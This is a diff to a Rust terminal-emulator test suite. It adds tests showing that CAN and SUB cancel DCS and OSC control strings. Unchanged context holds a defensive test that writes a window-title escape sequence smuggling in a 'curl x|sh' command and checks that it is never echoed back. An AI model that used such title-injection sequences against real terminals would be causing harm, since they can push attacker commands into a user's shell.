@@ -24,6 +24,8 @@ pub fn cases() -> Vec<Case> {
         case!(Reports, Pass, decrqss_long_request_is_invalid),
         case!(Reports, Pass, decrqss_does_not_disturb_screen),
         case!(Reports, Pass, decrqss_mirror_never_replies),
+        case!(Reports, Pass, cancelled_dcs_is_dropped),
+        case!(Reports, Pass, cancelled_osc_is_dropped),
     ]
 }
 
@@ -57,6 +59,32 @@ fn xtversion_ignores_attacker_title() {
     t.w("\x1b]2;pwn\r\ncurl x|sh\x07");
     let r = t.query("\x1b[>q");
     assert!(!r.contains("pwn") && reply_is_safe(&r), "{r:?}");
+}
+
+/// xterm: CAN and SUB cancel a control string, they do not end it.
+fn cancelled_dcs_is_dropped() {
+    for cut in ["\x18", "\x1a"] {
+        let mut t = Vt::new();
+        assert_eq!(t.query(format!("\x1bP$qm{cut}")), "", "{cut:?}");
+        // A sixel image would move the cursor below itself.
+        t.w(format!("\x1bPq#1;2;100;0;0#1~~~{cut}"));
+        t.assert_cursor(1, 1);
+        assert_eq!(rq(&mut t, "m"), ok("0m"));
+        t.w("ab");
+        assert_eq!(t.ch(1, 1), 'a');
+    }
+}
+
+fn cancelled_osc_is_dropped() {
+    for cut in ["\x18", "\x1a"] {
+        let mut t = Vt::new();
+        t.w("\x1b]2;kept\x07");
+        t.w(format!("\x1b]2;cut{cut}"));
+        assert_eq!(t.t.title(), "kept", "{cut:?}");
+        assert_eq!(t.query(format!("\x1b]11;?{cut}")), "", "{cut:?}");
+        t.w("ab");
+        assert_eq!(t.ch(1, 1), 'a');
+    }
 }
 
 fn decrqss_sgr_default() {
